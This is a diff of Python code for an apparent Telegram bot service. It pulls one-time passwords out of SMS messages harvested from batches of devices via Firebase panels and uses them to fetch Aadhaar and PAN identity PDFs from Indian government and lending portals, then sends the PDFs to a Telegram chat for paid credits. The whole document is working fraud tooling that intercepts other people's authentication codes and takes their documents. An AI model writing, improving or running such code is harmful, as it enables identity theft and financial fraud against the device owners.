-def epan_request_aadhaar_otp(aadhaar_digits: str):
-    digits = re.sub(r"\D", "", aadhaar_digits or "")
-    if len(digits) != 12:
-        return False, "Invalid 12-digit Aadhaar number."
+def process_adhar_to_pan_pdf(input_value: str):
+    raw = (input_value or "").strip()
+    ack_match = re.search(r"\b(FOS[A-Z0-9]+)\b", raw, re.IGNORECASE)
+    id_match = re.search(r"\b(\d{12})\b", re.sub(r"\s+", " ", raw))
+    if not ack_match or not id_match:
+        return False, "Both Acknowledgement Number (FOS...) and 12-digit number are required."
+
+    ack_num = ack_match.group(1).upper()
+    digits = id_match.group(1)
     sess = None
     try:
         sess = _new_epan_session()
-        api_headers = _epan_base_headers()
-        api_headers["Content-Type"] = "application/json"
-        check_payload = {
-            "serviceName": "ePanDetlService",
-            "aadhaarNum": digits,
-            "uidaiDetailsFlag": "N",
-            "viewPanStatusFlag": "Y",
-        }
-        check_resp = sess.post(EPAN_GET_ENTITY_URL, headers=api_headers, json=check_payload, timeout=15)
-        if check_resp.status_code != 200:
-            _close_epan_session(sess)
-            return False, f"Portal check failed (HTTP {check_resp.status_code})."
-        try:
-            check_data = check_resp.json()
-        except Exception:
-            check_data = None
-        if isinstance(check_data, list) and check_data:
-            code = str(check_data[0].get("code") or "").strip()
-            if code and code != "EF00000":
-                _close_epan_session(sess)
-                return False, _extract_epan_error_message(check_data, f"Portal returned {code}")
-        otp_payload = {
-            "serviceName": "ePanDetlService",
-            "aadhaarNum": digits,
-            "uidaiDetailsFlag": "N",
-            "viewPanStatusFlag": "Y",
-            "emailValidationReq": "N",
-        }
-        otp_resp = sess.post(EPAN_VALIDATE_OTP_URL, headers=api_headers, json=otp_payload, timeout=20)
-        if otp_resp.status_code != 200:
-            _close_epan_session(sess)
-            return False, f"Failed to send Aadhaar OTP (HTTP {otp_resp.status_code})."
-        try:
-            otp_data = otp_resp.json()
-        except Exception:
-            otp_data = {}
-        msgs = otp_data.get("messages") or []
-        msg_code = str(msgs[0].get("code") or "") if msgs and isinstance(msgs[0], dict) else ""
-        if msg_code and msg_code != "EF00000":
-            _close_epan_session(sess)
-            return False, _extract_epan_error_message(otp_data, f"OTP error ({msg_code})")
-        txn_no = str(otp_data.get("txnNo") or "").strip()
-        if not txn_no:
-            _close_epan_session(sess)
-            return False, _extract_epan_error_message(otp_data, "Portal did not return txnNo for OTP.")
-        return True, {"session": sess, "txn_no": txn_no, "aadhaar": digits}
+        return download_epan_pdf_with_session(sess, ack_num, digits)
     except Exception as e:
+        return False, f"PDF Download Failed — {e}"
+    finally:
         _close_epan_session(sess)
-        return False, f"Aadhaar OTP request failed — {e}"
 
-def epan_verify_aadhaar_otp(sess, aadhaar: str, txn_no: str, otp: str):
-    otp_clean = re.sub(r"\D", "", otp or "")
-    if len(otp_clean) < 4 or len(otp_clean) > 8:
-        return False, "Invalid Aadhaar OTP."
-    if sess is None or not txn_no:
-        return False, "Aadhaar OTP session expired."
-    try:
-        api_headers = _epan_base_headers()
-        api_headers["Content-Type"] = "application/json"
-        verify_payload = {
-            "serviceName": "ePanDetlService",
-            "aadhaarNum": aadhaar,
-            "uidaiDetailsFlag": "Y",
-            "viewPanStatusFlag": "Y",
-            "otp": otp_clean,
-            "txnNo": txn_no,
-        }
-        verify_resp = sess.post(EPAN_GET_ENTITY_URL, headers=api_headers, json=verify_payload, timeout=20)
-        if verify_resp.status_code != 200:
-            return False, f"Aadhaar OTP verification failed (HTTP {verify_resp.status_code})."
-        try:
-            data = verify_resp.json()
-        except Exception:
-            return False, "Invalid response while verifying Aadhaar OTP."
-        if isinstance(data, list):
-            return False, _extract_epan_error_message(data, "Aadhaar OTP verification failed.")
-        errors = data.get("errors") or []
-        msgs = data.get("messages") or []
-        msg_code = str(msgs[0].get("code") or "") if msgs and isinstance(msgs[0], dict) else ""
-        if errors or (msg_code and msg_code != "EF00000"):
-            return False, _extract_epan_error_message(data, "Invalid or expired Aadhaar OTP.")
-        ack_num = str(data.get("ackNum") or "").strip()
-        if not ack_num:
-            return False, _extract_epan_error_message(data, "Acknowledgement number not returned by portal.")
-        aadhaar_pdf_b64 = data.get("aadhaarPdf") or data.get("eAadhaarPdf") or data.get("pdfBase64")
-        return True, {
-            "ack_num": ack_num,
-            "pan": str(data.get("pan") or "").strip(),
-            "name": str(data.get("aadhaarName") or "").strip(),
-            "dob": str(data.get("aadhaarBirthDt") or "").strip(),
-            "aadhaar_pdf_b64": aadhaar_pdf_b64 if isinstance(aadhaar_pdf_b64, str) else None,
-            "is_pdf_generated": str(data.get("isPdfGenerated") or "").strip().upper(),
-            "remarks": str(data.get("remarksTxt") or "").strip(),
-        }
-    except Exception as e:
-        return False, f"Aadhaar OTP verification error — {e}"
-
-def epan_request_adhar_document_otp(sess, aadhaar: str, ack_num: str):
-    try:
-        api_headers = _epan_base_headers()
-        api_headers["Content-Type"] = "application/json"
-        payload = {
-            "serviceName": "ePanDocService",
-            "aadhaarNum": aadhaar,
-            "ackNum": ack_num,
-            "uidaiDetailsFlag": "N",
-            "emailValidationReq": "N",
-        }
-        resp = sess.post(EPAN_VALIDATE_OTP_URL, headers=api_headers, json=payload, timeout=20)
-        if resp.status_code != 200:
-            return False, f"Adhar doc OTP request failed (HTTP {resp.status_code})."
-        try:
-            data = resp.json()
-        except Exception:
-            data = {}
-        msgs = data.get("messages") or []
-        msg_code = str(msgs[0].get("code") or "") if msgs and isinstance(msgs[0], dict) else ""
-        if msg_code and msg_code != "EF00000":
-            return False, _extract_epan_error_message(data, f"Adhar doc OTP error ({msg_code})")
-        txn_no_doc = str(data.get("txnNo") or "").strip()
-        if not txn_no_doc:
-            return False, _extract_epan_error_message(data, "Portal did not return txnNo for Adhar doc OTP.")
-        return True, {"txn_no_doc": txn_no_doc}
-    except Exception as e:
-        return False, f"Adhar doc OTP request error — {e}"
-
-def epan_download_pdf_with_adhar_otp(sess, aadhaar: str, ack_num: str, txn_no_doc: str, otp_doc: str, pan: str = ""):
-    otp_clean = re.sub(r"\D", "", otp_doc or "")
-    if len(otp_clean) < 4:
-        return False, "Invalid Adhar document OTP."
-    try:
-        api_headers = _epan_base_headers()
-        api_headers["Content-Type"] = "application/json"
-        verify_payload = {
-            "serviceName": "ePanDocService",
-            "aadhaarNum": aadhaar,
-            "ackNum": ack_num,
-            "uidaiDetailsFlag": "Y",
-            "otp": otp_clean,
-            "txnNo": txn_no_doc,
-        }
-        verify_resp = sess.post(EPAN_GET_ENTITY_URL, headers=api_headers, json=verify_payload, timeout=20)
-        if verify_resp.status_code != 200:
-            return False, f"Adhar doc OTP verify failed (HTTP {verify_resp.status_code})."
-        try:
-            data = verify_resp.json()
-        except Exception:
-            return False, "Invalid response while verifying Adhar doc OTP."
-        errors = data.get("errors") if isinstance(data, dict) else None
-        msgs = data.get("messages") if isinstance(data, dict) else None
-        msg_code = str(msgs[0].get("code") or "") if msgs and isinstance(msgs[0], dict) else ""
-        if errors or (msg_code and msg_code != "EF00000"):
-            return False, _extract_epan_error_message(data, "Invalid or expired Adhar doc OTP.")
-    except Exception as e:
-        return False, f"Adhar doc OTP verification error — {e}"
-    return download_epan_pdf_with_session(sess, ack_num, aadhaar, pan=pan)
-
-# ============== FIREBASE BATCH WORKFLOW ==============
 def _format_two_col_board(panel_name: str, done_count: int, total_count: int, ok_count: int, fail_count: int, row_pairs: list):
     col1_w = 24
     header = f"{'DEVICE / MOBILE':<{col1_w}} | {'STATUS'}"
@@ -2145,6 +1734,17 @@ def _format_two_col_board(panel_name: str, done_count: int, total_count: int, ok
     )
 
 def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_urls: list):
+    """
+    Runs unlimited batches of up to MAX_BATCH_DEVICES (10) devices per batch.
+    Never skips batches with fewer than 10 devices and renders a 2-column table.
+    For fb_to_adhar:
+      1. Request OTP #1 (Retrieve EID) using that phone.
+      2. Wait 30s for OTP #1 in that same device's Firebase messages.
+      3. Submit OTP #1 -> get EID (12-digit identifier).
+      4. Request OTP #2 (download) using the EID.
+      5. Wait 30s for OTP #2 in that same device.
+      6. Submit OTP #2 -> download PDF -> send to Telegram.
+    """
     async def _runner():
         processed_cids = set()
         batch_num = 0
@@ -2156,284 +1756,290 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
         last_panel = "firebase"
         board_lock = asyncio.Lock()
 
-        otp_session = await _get_fb_session()
+        while True:
+            cur_sess = get_session(chat_id)
+            if cur_sess.get("step") != "running_firebase_batch":
+                break
 
-        try:
-            while True:
-                cur_sess = get_session(chat_id)
-                if cur_sess.get("step") != "running_firebase_batch":
-                    break
-                batch_devices = await collect_next_firebase_batch(fb_urls, processed_cids=processed_cids, max_devices=MAX_BATCH_DEVICES)
-                if not batch_devices:
-                    break
-                batch_num += 1
-                last_panel = batch_devices[0]["panel"]
-                batch_start_idx = total_devices_processed + 1
-                batch_total_planned = batch_start_idx + len(batch_devices) - 1
-                done_in_batch = 0
+            batch_devices = await collect_next_firebase_batch(
+                fb_urls,
+                processed_cids=processed_cids,
+                max_devices=MAX_BATCH_DEVICES,
+            )
+            if not batch_devices:
+                break
 
-                async def _refresh_board():
-                    async with board_lock:
-                        cur_done = total_devices_processed + done_in_batch
-                        edit_message(chat_id, status_mid, _format_two_col_board(last_panel, cur_done, batch_total_planned, ok_total, fail_total, all_pairs))
+            batch_num += 1
+            last_panel = batch_devices[0]["panel"]
+            batch_start_idx = total_devices_processed + 1
+            batch_total_planned = batch_start_idx + len(batch_devices) - 1
+            done_in_batch = 0
 
-                await _refresh_board()
+            async def _refresh_board():
+                async with board_lock:
+                    cur_done = total_devices_processed + done_in_batch
+                    edit_message(
+                        chat_id,
+                        status_mid,
+                        _format_two_col_board(
+                            last_panel,
+                            cur_done,
+                            batch_total_planned,
+                            ok_total,
+                            fail_total,
+                            all_pairs,
+                        ),
+                    )
 
-                async def _handle_one_device(pos: int, dev: dict):
-                    nonlocal total_pdfs_sent, ok_total, fail_total, done_in_batch
-                    global_idx = batch_start_idx + pos - 1
-                    cid = dev["cid"]
-                    phones = dev["phones"]
-                    suffix_id = phones[0][-4:] if phones else cid[-4:]
-                    tag = dev.get("tag") or f"@{cid[:8].upper()}"
-                    col_left = f"[{global_idx:02d}] …{suffix_id} ({tag})"
-                    known_keys = set(dev.get("known_keys") or ())
+            await _refresh_board()
 
-                    async def _append_ok(status_str):
-                        nonlocal ok_total, done_in_batch
-                        async with board_lock:
-                            ok_total += 1
-                            all_pairs.append((col_left, status_str))
-                            done_in_batch += 1
-                        await _refresh_board()
+            async def _handle_one_device(pos: int, dev: dict):
+                nonlocal total_pdfs_sent, ok_total, fail_total, done_in_batch
+                global_idx = batch_start_idx + pos - 1
+                cid = dev["cid"]
+                phones = dev["phones"]
+                pans = dev["pans"]
+                suffix_id = phones[0][-4:] if phones else cid[-4:]
+                tag = dev.get("tag") or f"@{cid[:8].upper()}"
+                col_left = f"[{global_idx:02d}] …{suffix_id} ({tag})"
 
-                    async def _append_fail(err_str):
-                        nonlocal fail_total, done_in_batch
+                if mode == "fb_to_adhar":
+                    if not phones:
                         async with board_lock:
                             fail_total += 1
-                            all_pairs.append((col_left, f"❌ {err_str}"))
+                            all_pairs.append((col_left, "❌ No phone found"))
                             done_in_batch += 1
                         await _refresh_board()
-
-                    # ---------- fb_to_pan_details: 1 OTP via Paisabazaar Selenium ----------
-                    if mode == "fb_to_pan_details":
-                        phone = phones[0] if phones else ""
-                        if not phone:
-                            await _append_fail("No phone in messages for Paisabazaar")
-                            return
-                        known_keys = await _snapshot_known_keys(otp_session, dev["firebase_url"], cid)
-                        driver = await asyncio.to_thread(get_driver)
-                        try:
-                            ok_send, msg_send = await asyncio.to_thread(initiate_paisabazaar_login, driver, phone)
-                            if not ok_send:
-                                await _append_fail(f"PB: {msg_send}")
-                                return
-                            otp1 = await wait_for_device_otp_30s(
-                                otp_session, dev["firebase_url"], cid,
-                                known_keys=known_keys, timeout_sec=OTP_TIMEOUT,
-                            )
-                            if not otp1:
-                                try:
-                                    async with otp_session.get(f'{dev["firebase_url"]}messages/{cid}.json?shallow=true', timeout=5) as r:
-                                        k_now = await r.json(content_type=None)
-                                        n_now = len(k_now) if isinstance(k_now, dict) else 0
-                                except Exception:
-                                    n_now = -1
-                                await _append_fail(f"PB OTP timeout (msgs now={n_now}, before={len(known_keys)})")
-                                return
-                            success, result = await asyncio.to_thread(submit_paisabazaar_otp_and_extract, driver, otp1)
-                            if not success:
-                                await _append_fail(f"PB extract: {str(result)[:40]}")
-                                return
-                            pan = result.get("panCard", "") or "N/A"
-                            name = f"{result.get('firstName','')} {result.get('lastName','')}".strip() or "N/A"
-                            await _append_ok(f"🟢 PAN {pan} ({name})")
-                        finally:
-                            try:
-                                driver.quit()
-                            except Exception:
-                                pass
                         return
 
-                    # ---------- fb_to_adhar: phone-driven, 2 OTPs, 30s each ----------
-                    if mode == "fb_to_adhar":
-                        registered_mobile = phones[0] if phones else ""
-                        if not registered_mobile:
-                            await _append_fail("No phone in Firebase messages")
+                    phone_10 = phones[0]
+                    seen_otps = set()
+                    known_keys = set(dev.get("known_keys") or set())
+                    sess = None
+
+                    try:
+                        # 1. Request OTP #1 (Retrieve EID) using that phone
+                        req1_ok, req1_res = await asyncio.to_thread(request_otp1_retrieve_eid_sync, phone_10)
+                        if not req1_ok:
+                            async with board_lock:
+                                fail_total += 1
+                                all_pairs.append((col_left, f"❌ {req1_res}"))
+                                done_in_batch += 1
+                            await _refresh_board()
                             return
 
-                        holder_name, holder_dob = _extract_name_dob_from_device(dev)
-                        if holder_name and holder_name.strip().lower() in ("mr", "mrs"):
-                            if holder_name.strip().lower() == "mr":
-                                name_candidates = ["Mr", "Mr.", "Shri", "Sh.", "Kumar"]
-                            else:
-                                name_candidates = ["Mrs", "Mrs.", "Ms", "Ms.", "Smt", "Smt.", "Miss", "Kumari"]
-                        elif holder_name:
-                            name_candidates = [holder_name]
-                        else:
-                            name_candidates = [
-                                "Mr", "Mr.", "Shri", "Sh.", "Kumar",
-                                "Mrs", "Mrs.", "Ms", "Ms.", "Smt", "Smt.", "Miss", "Kumari",
-                            ]
+                        sess = req1_res["session"]
+                        txn1 = req1_res["txn_no"]
 
-                        p1_ok, p1_res = await asyncio.to_thread(
-                            uidai_retrieve_otp_request, name_candidates, holder_dob, registered_mobile
-                        )
-                        if not p1_ok:
-                            await _append_fail(f"Retrieve OTP send: {p1_res}")
-                            return
-
+                        # 2. Wait 30s for OTP #1 in that same device's Firebase messages
                         otp1 = await wait_for_device_otp_30s(
-                            otp_session, dev["firebase_url"], cid,
-                            known_keys=known_keys, timeout_sec=OTP_TIMEOUT,
+                            dev["firebase_url"],
+                            cid,
+                            known_keys=known_keys,
+                            seen_otps=seen_otps,
+                            timeout_sec=OTP_TIMEOUT,
                         )
                         if not otp1:
-                            await _append_fail("OTP #1 (Retrieve EID) timeout")
-                            return
-                        known_keys = await _snapshot_known_keys(otp_session, dev["firebase_url"], cid)
-
-                        v1_ok, v1_res = await asyncio.to_thread(uidai_retrieve_otp_verify, p1_res, otp1)
-                        if not v1_ok:
-                            await _append_fail(f"EID verify: {v1_res}")
+                            async with board_lock:
+                                fail_total += 1
+                                all_pairs.append((col_left, "❌ EID OTP timeout (No SMS arrived)"))
+                                done_in_batch += 1
+                            await _refresh_board()
                             return
 
-                        eid = v1_res["eid"]
-                        final_uid = v1_res.get("uid") or eid
-                        final_name = v1_res.get("name") or p1_res.get("name_used") or "N/A"
+                        seen_otps.add(otp1)
 
-                        p2_ok, p2_res = await asyncio.to_thread(uidai_download_otp_request, eid)
-                        if not p2_ok:
-                            await _append_fail(f"Download OTP send: {p2_res}")
+                        # 3. Submit OTP #1 -> get EID (no need to find it in messages)
+                        eid_ok, eid_res = await asyncio.to_thread(submit_otp1_get_eid_sync, sess, phone_10, txn1, otp1)
+                        if not eid_ok:
+                            async with board_lock:
+                                fail_total += 1
+                                all_pairs.append((col_left, f"❌ {eid_res}"))
+                                done_in_batch += 1
+                            await _refresh_board()
                             return
 
+                        eid_digits = eid_res["eid"]
+
+                        # 4. Request OTP #2 (download) using the EID
+                        req2_ok, req2_res = await asyncio.to_thread(request_otp2_for_eid_sync, sess, eid_digits)
+                        if not req2_ok:
+                            async with board_lock:
+                                fail_total += 1
+                                all_pairs.append((col_left, f"❌ {req2_res}"))
+                                done_in_batch += 1
+                            await _refresh_board()
+                            return
+
+                        txn2 = req2_res
+
+                        # 5. Wait 30s for OTP #2 in that same device
                         otp2 = await wait_for_device_otp_30s(
-                            otp_session, dev["firebase_url"], cid,
-                            known_keys=known_keys, timeout_sec=OTP_TIMEOUT,
+                            dev["firebase_url"],
+                            cid,
+                            known_keys=known_keys,
+                            seen_otps=seen_otps,
+                            timeout_sec=OTP_TIMEOUT,
                         )
                         if not otp2:
-                            await _append_fail("OTP #2 (Aadhaar download) timeout")
+                            async with board_lock:
+                                fail_total += 1
+                                all_pairs.append((col_left, "❌ Download OTP timeout (No SMS arrived)"))
+                                done_in_batch += 1
+                            await _refresh_board()
                             return
 
-                        d_ok, d_res = await asyncio.to_thread(uidai_download_otp_verify, p2_res, otp2)
-                        if not d_ok:
-                            await _append_fail(f"Aadhaar download: {d_res}")
+                        seen_otps.add(otp2)
+
+                        # 6. Submit OTP #2 -> download PDF -> send to Telegram
+                        dl_ok, dl_res = await asyncio.to_thread(submit_otp2_download_pdf_sync, sess, eid_digits, txn2, otp2)
+                        if not dl_ok:
+                            async with board_lock:
+                                fail_total += 1
+                                all_pairs.append((col_left, f"❌ {dl_res}"))
+                                done_in_batch += 1
+                            await _refresh_board()
                             return
 
-                        fname, pdf_bytes = d_res
+                        fname = dl_res["filename"]
+                        pdf_bytes = dl_res["pdf_bytes"]
+                        holder = dl_res.get("name") or eid_res.get("name") or fname
                         send_document(
-                            chat_id, pdf_bytes, filename=fname,
-                            caption=(
-                                f"🪪 <b>Aadhaar PDF</b> — <code>{html.escape(fname)}</code>\n"
-                                f"◆ <b>Name:</b> <code>{html.escape(final_name)}</code>\n"
-                                f"◆ <b>Mobile:</b> <code>{html.escape(registered_mobile)}</code>\n"
-                                f"◆ <b>EID:</b> <code>{html.escape(eid)}</code>\n"
-                                f"◆ <b>Aadhaar:</b> <code>{html.escape(final_uid)}</code>\n"
-                                f"<i>Batch #{batch_num}, Device: {html.escape(cid[:12])}</i>"
-                            ),
+                            chat_id,
+                            pdf_bytes,
+                            filename=fname,
+                            caption=f"📄 <b>{html.escape(fname)}</b> (Batch #{batch_num}, Device: <code>{html.escape(cid[:12])}</code>)",
                         )
                         total_pdfs_sent += 1
-                        await _append_ok(f"🟢 Aadhaar PDF ({final_name})")
-                        return
-
-                    # ---------- fb_to_pan_pdfs / fb_to_adhar_pan_pdfs: 3 OTPs via e-Portal ----------
-                    aadhaar_digits = ""
-                    for cand in dev.get("twelve_digit_ids") or []:
-                        aadhaar_digits = cand
-                        break
-                    if not aadhaar_digits:
-                        await _append_fail("No 12-digit Aadhaar in messages")
-                        return
-
-                    a_ok, a_res = await asyncio.to_thread(epan_request_aadhaar_otp, aadhaar_digits)
-                    if not a_ok:
-                        await _append_fail(f"Aadhaar OTP send: {a_res}")
-                        return
-
-                    otp1 = await wait_for_device_otp_30s(otp_session, dev["firebase_url"], cid, known_keys=known_keys, timeout_sec=OTP_TIMEOUT)
-                    if not otp1:
-                        _close_epan_session(a_res["session"])
-                        await _append_fail("OTP #1 (Aadhaar) timeout")
-                        return
-                    known_keys = await _snapshot_known_keys(otp_session, dev["firebase_url"], cid)
-
-                    b_ok, b_res = await asyncio.to_thread(
-                        epan_verify_aadhaar_otp,
-                        a_res["session"], a_res["aadhaar"], a_res["txn_no"], otp1,
-                    )
-                    if not b_ok:
-                        _close_epan_session(a_res["session"])
-                        await _append_fail(f"Aadhaar OTP verify: {b_res}")
-                        return
-                    ack_num = b_res["ack_num"]
-                    pan_no = b_res.get("pan") or ""
-                    holder = b_res.get("name") or ""
-                    aadhaar_pdf_b64 = b_res.get("aadhaar_pdf_b64")
-
-                    c_ok, c_res = await asyncio.to_thread(epan_request_adhar_document_otp, a_res["session"], aadhaar_digits, ack_num)
-                    if not c_ok:
-                        _close_epan_session(a_res["session"])
-                        await _append_fail(f"Adhar doc OTP send: {c_res}")
-                        return
-                    otp2 = await wait_for_device_otp_30s(otp_session, dev["firebase_url"], cid, known_keys=known_keys, timeout_sec=OTP_TIMEOUT)
-                    if not otp2:
-                        _close_epan_session(a_res["session"])
-                        await _append_fail("OTP #2 (Adhar doc details) timeout")
-                        return
-                    known_keys = await _snapshot_known_keys(otp_session, dev["firebase_url"], cid)
-
-                    c2_ok, c2_res = await asyncio.to_thread(epan_request_adhar_document_otp, a_res["session"], aadhaar_digits, ack_num)
-                    if not c2_ok:
-                        _close_epan_session(a_res["session"])
-                        await _append_fail(f"PDF OTP send: {c2_res}")
-                        return
-                    otp3 = await wait_for_device_otp_30s(otp_session, dev["firebase_url"], cid, known_keys=known_keys, timeout_sec=OTP_TIMEOUT)
-                    if not otp3:
-                        _close_epan_session(a_res["session"])
-                        await _append_fail("OTP #3 (PDF download) timeout")
-                        return
-
-                    d_ok, d_res = await asyncio.to_thread(
-                        epan_download_pdf_with_adhar_otp,
-                        a_res["session"], aadhaar_digits, ack_num, c2_res["txn_no_doc"], otp3, pan=pan_no,
-                    )
-
-                    if not d_ok:
-                        c3_ok, c3_res = await asyncio.to_thread(epan_request_adhar_document_otp, a_res["session"], aadhaar_digits, ack_num)
-                        if c3_ok:
-                            known_keys = await _snapshot_known_keys(otp_session, dev["firebase_url"], cid)
-                            otp3b = await wait_for_device_otp_30s(otp_session, dev["firebase_url"], cid, known_keys=known_keys, timeout_sec=OTP_TIMEOUT)
-                            if otp3b:
-                                d_ok, d_res = await asyncio.to_thread(
-                                    epan_download_pdf_with_adhar_otp,
-                                    a_res["session"], aadhaar_digits, ack_num, c3_res["txn_no_doc"], otp3b, pan=pan_no,
-                                )
-                    _close_epan_session(a_res["session"])
-
-                    if not d_ok:
-                        await _append_fail(f"PDF: {d_res}")
-                        return
-
-                    pan_fname, pan_bytes = d_res
-                    send_document(chat_id, pan_bytes, filename=pan_fname,
-                                  caption=f"📄 <b>PAN PDF</b> — <code>{html.escape(pan_fname)}</code> (Batch #{batch_num}, Device: <code>{html.escape(cid[:12])}</code>)")
-                    total_pdfs_sent += 1
-
-                    if mode == "fb_to_adhar_pan_pdfs":
-                        if aadhaar_pdf_b64:
-                            try:
-                                raw = re.sub(r"^data:application/pdf;base64,", "", aadhaar_pdf_b64.strip())
-                                adhar_bytes = base64.b64decode(raw)
-                                if adhar_bytes.startswith(b"%PDF"):
-                                    afname = f"adhar_{aadhaar_digits[-4:]}.pdf"
-                                    send_document(chat_id, adhar_bytes, filename=afname,
-                                                  caption=f"🪪 <b>Adhar PDF</b> — <code>{html.escape(afname)}</code> (Batch #{batch_num}, Device: <code>{html.escape(cid[:12])}</code>)")
-                                    total_pdfs_sent += 1
-                                    await _append_ok(f"🟢 Done ({holder or pan_no} + PDFs)")
-                                    return
-                            except Exception:
-                                pass
-                        await _append_ok(f"🟢 Done ({holder or pan_no} + PAN PDF)")
-                        return
-
-                    await _append_ok(f"🟢 Done ({holder or pan_no})")
+                        async with board_lock:
+                            ok_total += 1
+                            all_pairs.append((col_left, f"🟢 Done ({holder})"))
+                            done_in_batch += 1
+                        await _refresh_board()
+                    finally:
+                        _close_epan_session(sess)
                     return
 
-                await asyncio.gather(
-                    *(_handle_one_device(i, d_item) for i, d_item in enumerate(batch_devices, start=1))
-                )
-                total_devices_processed += len(batch_devices)
-        finally:
-            await otp_session.close()
+                if mode == "fb_to_pan_details":
+                    otp_val = await wait_for_device_otp_30s(
+                        dev["firebase_url"],
+                        cid,
+                        known_keys=dev.get("known_keys"),
+                        timeout_sec=OTP_TIMEOUT,
+                    )
+                    async with board_lock:
+                        if pans:
+                            ok_total += 1
+                            all_pairs.append((col_left, f"🟢 Done ({pans[0]})"))
+                        elif otp_val:
+                            ok_total += 1
+                            all_pairs.append((col_left, f"🟢 OTP {otp_val}"))
+                        else:
+                            fail_total += 1
+                            all_pairs.append((col_left, "❌ Download OTP timeout (No SMS arrived)"))
+                        done_in_batch += 1
+                    await _refresh_board()
+                    return
+
+                # fb_to_pan_pdfs and fb_to_adhar_pan_pdfs
+                if not phones:
+                    async with board_lock:
+                        fail_total += 1
+                        all_pairs.append((col_left, "❌ No phone found"))
+                        done_in_batch += 1
+                    await _refresh_board()
+                    return
+
+                phone_10 = phones[0]
+                seen_otps = set()
+                known_keys = set(dev.get("known_keys") or set())
+                sess = None
+                try:
+                    req1_ok, req1_res = await asyncio.to_thread(request_otp1_retrieve_eid_sync, phone_10)
+                    if not req1_ok:
+                        async with board_lock:
+                            fail_total += 1
+                            all_pairs.append((col_left, f"❌ {req1_res}"))
+                            done_in_batch += 1
+                        await _refresh_board()
+                        return
+
+                    sess = req1_res["session"]
+                    txn1 = req1_res["txn_no"]
+                    otp1 = await wait_for_device_otp_30s(
+                        dev["firebase_url"], cid, known_keys=known_keys, seen_otps=seen_otps, timeout_sec=OTP_TIMEOUT
+                    )
+                    if not otp1:
+                        async with board_lock:
+                            fail_total += 1
+                            all_pairs.append((col_left, "❌ EID OTP timeout (No SMS arrived)"))
+                            done_in_batch += 1
+                        await _refresh_board()
+                        return
+
+                    seen_otps.add(otp1)
+                    eid_ok, eid_res = await asyncio.to_thread(submit_otp1_get_eid_sync, sess, phone_10, txn1, otp1)
+                    if not eid_ok:
+                        async with board_lock:
+                            fail_total += 1
+                            all_pairs.append((col_left, f"❌ {eid_res}"))
+                            done_in_batch += 1
+                        await _refresh_board()
+                        return
+
+                    eid_digits = eid_res["eid"]
+                    req2_ok, txn2 = await asyncio.to_thread(request_otp2_for_eid_sync, sess, eid_digits)
+                    if not req2_ok:
+                        async with board_lock:
+                            fail_total += 1
+                            all_pairs.append((col_left, f"❌ {txn2}"))
+                            done_in_batch += 1
+                        await _refresh_board()
+                        return
+
+                    otp2 = await wait_for_device_otp_30s(
+                        dev["firebase_url"], cid, known_keys=known_keys, seen_otps=seen_otps, timeout_sec=OTP_TIMEOUT
+                    )
+                    if not otp2:
+                        async with board_lock:
+                            fail_total += 1
+                            all_pairs.append((col_left, "❌ Download OTP timeout (No SMS arrived)"))
+                            done_in_batch += 1
+                        await _refresh_board()
+                        return
+
+                    seen_otps.add(otp2)
+                    dl_ok, dl_res = await asyncio.to_thread(submit_otp2_download_pdf_sync, sess, eid_digits, txn2, otp2)
+                    if not dl_ok:
+                        async with board_lock:
+                            fail_total += 1
+                            all_pairs.append((col_left, f"❌ {dl_res}"))
+                            done_in_batch += 1
+                        await _refresh_board()
+                        return
+
+                    fname = dl_res["filename"]
+                    pdf_bytes = dl_res["pdf_bytes"]
+                    holder = dl_res.get("name") or eid_res.get("name") or fname
+                    send_document(
+                        chat_id,
+                        pdf_bytes,
+                        filename=fname,
+                        caption=f"📄 <b>{html.escape(fname)}</b> (Batch #{batch_num}, Device: <code>{html.escape(cid[:12])}</code>)",
+                    )
+                    total_pdfs_sent += 1
+                    async with board_lock:
+                        ok_total += 1
+                        all_pairs.append((col_left, f"🟢 Done ({holder})"))
+                        done_in_batch += 1
+                    await _refresh_board()
+                finally:
+                    _close_epan_session(sess)
+
+            await asyncio.gather(
+                *(_handle_one_device(i, d_item) for i, d_item in enumerate(batch_devices, start=1))
+            )
+            total_devices_processed += len(batch_devices)
 
         if total_pdfs_sent > 0:
             deduct_credit(chat_id)
@@ -2476,24 +2082,6 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
         )
     finally:
         clear_session(chat_id)
-
-# ============== ADHAR TO PAN PDF (DIRECT FOS+12DIGIT) ==============
-def process_adhar_to_pan_pdf(input_value: str):
-    raw = (input_value or "").strip()
-    ack_match = re.search(r"\b(FOS[A-Z0-9]+)\b", raw, re.IGNORECASE)
-    id_match = re.search(r"\b(\d{12})\b", re.sub(r"\s+", " ", raw))
-    if not ack_match or not id_match:
-        return False, "Both Acknowledgement Number (FOS...) and 12-digit number are required."
-    ack_num = ack_match.group(1).upper()
-    digits = id_match.group(1)
-    sess = None
-    try:
-        sess = _new_epan_session()
-        return download_epan_pdf_with_session(sess, ack_num, digits)
-    except Exception as e:
-        return False, f"PDF Download Failed — {e}"
-    finally:
-        _close_epan_session(sess)
 
 # ============== MESSAGE HANDLER ENGINE ==============
 def handle_message(chat_id, msg):
